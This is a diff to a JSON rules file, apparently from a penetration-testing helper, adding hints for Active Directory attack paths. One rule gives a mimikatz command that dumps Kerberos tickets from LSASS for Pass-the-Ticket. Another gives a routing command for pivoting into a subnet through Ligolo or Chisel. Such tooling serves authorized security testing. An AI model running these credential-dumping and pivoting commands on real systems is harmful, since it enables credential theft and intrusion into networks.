@@ -184,5 +184,20 @@
   "text": "{cred.user} looks like a service account - these are often over-privileged. Likely, not proven: check its rights in the Paths node panel.",
   "command": "",
   "cardId": "v10-ad-paths"
+ },
+ {
+  "id": "session-on-box-ptt", "tier": "definite", "confidence": "med",
+  "match": "boxSession",
+  "text": "Session on {target.name}: {session.user} is logged in with Kerberos TGT in LSASS - try Pass-the-Ticket with sekurlsa::tickets /export after you own the box.",
+  "command": ".\\mimikatz.exe \"privilege::debug\" \"sekurlsa::tickets /export\" \"exit\"",
+  "cardId": "v3-adx-7"
+ },
+ {
+  "id": "pivot-subnet-reachable", "tier": "definite", "confidence": "high",
+  "match": "boxPivot",
+  "text": "Pivot available via {target.name}: subnet {pivot.subnet} is reachable via Ligolo/Chisel through this host.",
+  "short": "Pivot via {target.name} → {pivot.subnet}",
+  "command": "sudo ip route add {pivot.subnet} dev ligolo",
+  "cardId": "v3-pivot-0"
  }
 ]
